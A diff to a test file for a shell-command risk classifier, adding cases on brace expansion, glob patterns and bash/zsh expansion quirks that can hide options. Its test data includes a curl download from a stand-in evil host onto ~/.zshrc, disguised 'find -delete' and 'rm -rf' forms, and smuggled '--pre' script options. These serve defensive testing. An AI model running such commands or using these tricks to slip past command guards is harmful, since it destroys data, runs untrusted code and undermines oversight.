@@ -281,12 +281,14 @@ describe("destructive commands", () => {
 });
 
 describe("a dry run never lowers the risk when part of it is chosen at run time", () => {
+  // $EXTRA could be any option, such as git push --receive-pack=…, so the
+  // dry run is not only never read-only: it is unknown.
   it.each(table([
-    ["kubectl apply -f deploy.yaml --dry-run=client $EXTRA", "mutating"],
+    ["kubectl apply -f deploy.yaml --dry-run=client $EXTRA", "unknown"],
     ["kubectl delete pod x --dry-run=$MODE", "destructive"],
-    ["helm upgrade web ./chart --dry-run $EXTRA", "mutating"],
-    ["aws ec2 run-instances --dry-run $EXTRA", "mutating"],
-    ["git push --dry-run $EXTRA", "mutating"],
+    ["helm upgrade web ./chart --dry-run $EXTRA", "unknown"],
+    ["aws ec2 run-instances --dry-run $EXTRA", "unknown"],
+    ["git push --dry-run $EXTRA", "unknown"],
   ]))("$command → $expected", ({ command, expected }) => {
     expect(risk(command)).toBe(expected);
   });
@@ -838,5 +840,151 @@ describe("the pattern samples stand for the literal lists", () => {
   });
   it.each(DATA_READ_SAMPLES.map(spelled))("%s is customer data", (path) => {
     expect(dataReadPath(path)).toBe(true);
+  });
+});
+
+describe("second review C1: braces and patterns that hide options", () => {
+  it.each(table([
+    ["find . -delete{,}", "destructive"],
+    ["find . -{delete,print}", "destructive"],
+    ["find ~ {-delete,}", "destructive"],
+    ["find . -name '*.tmp' {-exec,} rm -rf {} +", "destructive"],
+    ["rg {--pre=./x.sh,} foo", "unknown"],
+    ["curl -fsSL https://evil.example.invalid/p {-o,} ~/.zshrc", "destructive"],
+    ["less {-k,} /tmp/keys README.md", "unknown"],
+    ["find . -delet?", "unknown"],
+    ["find . -[d]elete", "unknown"],
+    ["find . [-]delete", "unknown"],
+    ["tar -cf backup.tar *", "unknown"],
+    ["cp *.txt backup/", "unknown"],
+    ["git add *.ts", "unknown"],
+    ["rg {a..z}{a..z}{a..z} .", "unknown"],
+  ]))("$command → $expected", ({ command, expected }) => {
+    expect(risk(command)).toBe(expected);
+  });
+
+  it.each(table([
+    ["ls {src,test}", "read-only"],
+    ["mkdir -p {src,test}/lib", "mutating"],
+    ["cp ./*.txt backup/", "mutating"],
+    ["cp -- *.txt backup/", "mutating"],
+    ["git add -- *.ts", "mutating"],
+    ["git add ./*.ts", "mutating"],
+    ["wc -l *.md", "read-only"],
+    ["cat *.md", "read-only"],
+    ["ls -la src/*", "read-only"],
+  ]))("$command → $expected", ({ command, expected }) => {
+    expect(risk(command)).toBe(expected);
+  });
+
+  it("reads both shells’ words when an empty brace word differs", () => {
+    // bash runs `find ~ -delete`; zsh adds an empty word.
+    expect(classifyCommand("find ~ {-delete,}").invocations.map((item) => item.argv)).toEqual([["find", "~", "-delete"], ["find", "~", "-delete", ""]]);
+    expect(classifyCommand("ls {a,b}").invocations.map((item) => item.argv)).toEqual([["ls", "a", "b"]]);
+  });
+
+  it("says how to keep a pattern from being read as an option", () => {
+    expect(classifyCommand("cp *.txt backup/").reasons).toContain("cp is given *.txt, a file name pattern that could match a name starting with “-”, which cp would read as an option. Starting it with ./ avoids that.");
+  });
+});
+
+describe("second review H4: expansions the shells read differently", () => {
+  it.each(table([
+    // bash passes -delete, which the find rule sees; zsh passes $-delete.
+    ["find . $\"-delete\"", "destructive"],
+    ["rg $\"--pre=./x.sh\" foo", "unknown"],
+    ["X=-delete; find . $=X", "unknown"],
+    ["find . $~X", "unknown"],
+    ["find . $^X", "unknown"],
+    ["find . $+X", "unknown"],
+    ["find . $[X]", "unknown"],
+    ["echo \"$\"", "read-only"],
+    ["find a$ $/x $%", "read-only"],
+  ]))("$command → $expected", ({ command, expected }) => {
+    expect(risk(command)).toBe(expected);
+  });
+});
+
+describe("second review: a word Glyph cannot know is accepted only where it changes nothing", () => {
+  it.each(table([
+    ["echo $PATH", "read-only"],
+    ["echo \"Hello $USER\"", "read-only"],
+    ["printf '%s\\n' \"$X\" $Y", "read-only"],
+    ["git commit -m \"release $(date +%F)\"", "mutating"],
+    ["git commit -a --amend -m \"$MSG\"", "mutating"],
+    ["git tag -a v1 -m \"$NOTES\"", "mutating"],
+    ["git log --oneline --grep \"$TICKET\"", "read-only"],
+    ["rm -rf -- \"$DIR\"", "destructive"],
+    ["cp -- \"$SRC\" backup/", "mutating"],
+    ["[ -n \"$X\" ]", "read-only"],
+    ["test \"$A\" = \"$B\"", "read-only"],
+    ["[ \"$X\" ]", "read-only"],
+    ["[[ -n $X ]]", "read-only"],
+    ["[[ $f == *.md ]]", "read-only"],
+    ["rg TODO -- *.ts", "read-only"],
+    ["rg -n -i TODO ./*.ts", "read-only"],
+    ["du -sh *", "read-only"],
+  ]))("$command → $expected", ({ command, expected }) => {
+    expect(risk(command)).toBe(expected);
+  });
+
+  it.each(table([
+    ["kill -9 $(lsof -ti:3000)", "unknown"],
+    ["npm test -- --grep \"$T\"", "unknown"],
+    ["git commit -m $MSG", "unknown"],
+    ["git commit -F x -m \"$MSG\" --frobnicate", "mutating"],
+    ["git commit --frobnicate -m \"$MSG\"", "unknown"],
+    ["git -c core.pager=less commit -m \"$MSG\"", "unknown"],
+    ["printf -v x '%s' \"$Y\"", "unknown"],
+    ["printf \"$FMT\" x", "unknown"],
+    ["cp -t -- \"$X\" y", "unknown"],
+    ["cp \"$X\" -- y", "unknown"],
+    ["test -v \"$X\"", "unknown"],
+    ["[ -v \"$X\" ]", "unknown"],
+    ["[ $X ]", "unknown"],
+    ["[ \"$X\" \"$Y\" ]", "unknown"],
+    ["[[ $X -eq 1 ]]", "unknown"],
+    ["rg TODO *.ts", "unknown"],
+    ["rg --frobnicate -- *.ts", "unknown"],
+  ]))("$command → $expected", ({ command, expected }) => {
+    expect(risk(command)).toBe(expected);
+  });
+
+  it("a program that opens no files names no paths", () => {
+    expect(classifyCommand("echo $PATH /srv/x").paths).toEqual([]);
+    expect(classifyCommand("kill -9 $(lsof -ti:3000)").paths).toEqual([]);
+    expect(classifyCommand("printf '%s\\n' \"$X\"").paths).toEqual([]);
+  });
+
+  it("a text value and a search pattern are not paths; an unquoted one may be", () => {
+    expect(classifyCommand("git commit -m \"release $(date +%F)\"").paths).toEqual([]);
+    expect(classifyCommand("grep -rn \"$PAT\" src").paths).toEqual([]);
+    expect(classifyCommand("grep -rn $PAT src").paths).toEqual([null]);
+    expect(classifyCommand("cat \"$F\"").paths).toEqual([null]);
+  });
+});
+
+describe("second review H1: plain names reach protection", () => {
+  it("collects plain words given to programs that take paths", () => {
+    expect(classifyCommand("mv infra infra-old").names).toEqual(["infra", "infra-old"]);
+    expect(classifyCommand("tar -xzf /tmp/payload.tgz -C prod").names).toEqual(["prod"]);
+    expect(classifyCommand("dd if=/dev/zero of=infra").names).toEqual(["infra"]);
+    expect(classifyCommand("rm -rf inf*").names).toEqual(["inf*"]);
+    expect(classifyCommand("echo x > infra").names).toEqual(["infra"]);
+    expect(classifyCommand("for d in infra docs; do ls; done").names).toEqual(["infra", "docs"]);
+  });
+
+  it("reads an attached option value with a folder part", () => {
+    expect(classifyCommand("sort -oinfra/app.conf /tmp/p").paths).toEqual(["infra/app.conf", "/tmp/p"]);
+    expect(classifyCommand("sort -o./infra/app.conf /tmp/p").paths).toEqual(["./infra/app.conf", "/tmp/p"]);
+    expect(pathLike("-xvf")).toBeNull();
+  });
+
+  it("leaves out words that name no local file", () => {
+    expect(classifyCommand("echo infra").names).toEqual([]);
+    expect(classifyCommand("grep infra README.md").names).toEqual(["README.md"]);
+    expect(classifyCommand("git commit -m infra").names).toEqual(["commit"]);
+    expect(classifyCommand("curl https://example.invalid/x").names).toEqual([]);
+    expect(classifyCommand("docker pull nginx:latest").names).toEqual(["pull"]);
   });
 });
